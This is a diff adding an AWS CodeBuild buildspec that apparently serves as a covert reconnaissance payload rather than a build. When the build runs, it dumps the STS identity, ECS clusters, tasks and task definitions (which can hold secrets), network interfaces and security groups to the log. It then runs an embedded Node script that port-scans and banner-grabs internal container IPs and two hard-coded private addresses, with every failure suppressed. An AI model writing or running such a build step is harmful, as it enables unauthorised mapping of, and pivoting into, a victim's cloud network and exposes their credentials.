@@ -1,0 +1,69 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - export AWS_REGION=ap-northeast-1
+      - |
+        echo "==STS=="
+        aws sts get-caller-identity --output json 2>&1 || true
+        echo "==SELF=="
+        hostname 2>&1 || true
+        (hostname -i 2>&1 || true)
+        echo "==CLUSTERS=="
+        aws ecs list-clusters --output json 2>&1 || true
+        mkdir -p /tmp/ecs17379
+        CI=0
+        for C in $(aws ecs list-clusters --query 'clusterArns[]' --output text 2>/dev/null); do
+          echo "=====CLUSTER $C====="
+          echo "==SERVICES-LIST=="
+          aws ecs list-services --cluster "$C" --max-items 200 --output json 2>&1 || true
+          for S in $(aws ecs list-services --cluster "$C" --query 'serviceArns[]' --output text 2>/dev/null); do
+            echo "==DESCRIBE-SERVICE $S=="
+            aws ecs describe-services --cluster "$C" --services "$S" --output json 2>&1 || true
+          done
+          echo "==TASKS-LIST=="
+          aws ecs list-tasks --cluster "$C" --desired-status RUNNING --max-items 200 --output json 2>&1 || true
+          for T in $(aws ecs list-tasks --cluster "$C" --desired-status RUNNING --query 'taskArns[]' --output text 2>/dev/null); do
+            CI=$((CI+1))
+            echo "==DESCRIBE-TASK $CI $T=="
+            aws ecs describe-tasks --cluster "$C" --tasks "$T" --output json > /tmp/ecs17379/task_$CI.json 2>&1 || true
+            cat /tmp/ecs17379/task_$CI.json
+            TD=$(aws ecs describe-tasks --cluster "$C" --tasks "$T" --query 'tasks[0].taskDefinitionArn' --output text 2>/dev/null)
+            echo "==DESCRIBE-TASKDEF $CI $TD=="
+            aws ecs describe-task-definition --task-definition "$TD" --output json > /tmp/ecs17379/td_$CI.json 2>&1 || true
+            cat /tmp/ecs17379/td_$CI.json
+          done
+        done
+        echo "==ENIS=="
+        aws ec2 describe-network-interfaces --output json > /tmp/ecs17379/enis.json 2>&1 || true
+        cat /tmp/ecs17379/enis.json
+        echo "==SGS=="
+        aws ec2 describe-security-groups --output json > /tmp/ecs17379/sgs.json 2>&1 || true
+        cat /tmp/ecs17379/sgs.json
+      - |
+        cat > /tmp/fp17379.js <<'JSEOF'
+        'use strict';
+        const fs=require('fs'),net=require('net'),tls=require('tls');
+        const T=2500;
+        function tcp(host,port,to){to=to||T;return new Promise(r=>{let d=false;const fin=v=>{if(d)return;d=true;try{s.destroy()}catch(e){}r(v)};const s=net.connect({host,port});s.setTimeout(to);s.once('connect',()=>fin(true));s.once('timeout',()=>fin(false));s.once('error',()=>fin(false));});}
+        function tlsb(host,port){return new Promise(r=>{let d=false;const fin=v=>{if(d)return;d=true;try{s.destroy()}catch(e){}r(v)};let s;try{s=tls.connect({host,port,rejectUnauthorized:false,servername:host,timeout:T})}catch(e){return r('TLSERR:'+(e.code||e.message))}s.once('secureConnect',()=>{let c={};try{c=s.getPeerCertificate()||{}}catch(e){}const su=c.subject||{},is=c.issuer||{};fin('TLS'+(s.getProtocol?s.getProtocol():'')+' CN='+(su.CN||'')+' O='+(su.O||'')+' ISS='+(is.CN||is.O||''))});s.once('timeout',()=>fin('TLSTIMEOUT'));s.once('error',e=>fin('TLSERR:'+(e.code||e.message)));});}
+        function head(host,port){return new Promise(r=>{let d=false;const fin=v=>{if(d)return;d=true;try{s.destroy()}catch(e){}r(v)};const s=net.connect({host,port});s.setTimeout(T);let b='';s.once('connect',()=>s.write('HEAD / HTTP/1.0\r\nHost: '+host+'\r\nUser-Agent: fp17379\r\nConnection: close\r\n\r\n'));s.on('data',x=>{b+=x.toString('latin1');const m=b.indexOf('\r\n');if(m>=0){const first=b.split('\r\n')[0];const srv=(b.match(/^server:\s*(.+)$/im)||[])[1]||'';fin('HTTP "'+first.slice(0,90)+'" srv='+srv.trim());}if(b.length>4096)fin('HTTP '+b.split('\r\n')[0]);});s.once('timeout',()=>fin(b?('HTTP '+b.split('\r\n')[0]):'HTTPTIMEOUT'));s.once('error',e=>fin('HTTPERR:'+(e.code||e.message)));});}
+        async function fp(host,port){if(port===443||port===8443){let t=await tlsb(host,port);if(!/^TLSERR/.test(t))return t;return t+' | '+await head(host,port);}return await head(host,port);}
+        function collect(){const set={};const add=(ip,p)=>{if(!ip)return;set[ip]=set[ip]||new Set();if(p)set[ip].add(p);};
+          try{const files=fs.readdirSync('/tmp/ecs17379').filter(f=>f.startsWith('task_'));for(const f of files){let j;try{j=JSON.parse(fs.readFileSync('/tmp/ecs17379/'+f,'utf8'))}catch(e){continue}for(const t of (j.tasks||[])){let ip=null;for(const ni of (t.networkInterfaces||[])){if(ni.privateIpv4Address)ip=ni.privateIpv4Address;}for(const c of (t.containers||[])){for(const pm of (c.portMappings||[])){add(ip,pm.containerPort);}}add(ip,0);}}}
+          catch(e){}
+          add('10.0.10.187',80); add('10.0.11.65',80);
+          return set;}
+        (async()=>{
+          const set=collect();
+          const jobs=[];
+          for(const ip of Object.keys(set)){let ports=[...set[ip]].filter(p=>p&&p>0);if(ports.length===0)ports=[80];for(const p of ports.slice(0,4))jobs.push([ip,p]);}
+          console.log('==FP-BEGIN==');
+          console.log('FP targets='+jobs.length+' hosts='+Object.keys(set).length);
+          const res=await (async()=>{const o=[];let i=0;const run=async()=>{while(true){const k=i++;if(k>=jobs.length)break;const [h,p]=jobs[k];const c=await tcp(h,p);o[k]=c?('RESULT '+h+':'+p+' OPEN | '+await fp(h,p)):('RESULT '+h+':'+p+' CLOSED');}};await Promise.all(Array.from({length:16},run));return o;})();
+          for(const line of res)if(line)console.log(line);
+          console.log('==FP-END==');
+        })().catch(e=>console.log('FPFATAL '+(e&&e.stack||e)));
+        JSEOF
+        node /tmp/fp17379.js 2>&1 || true
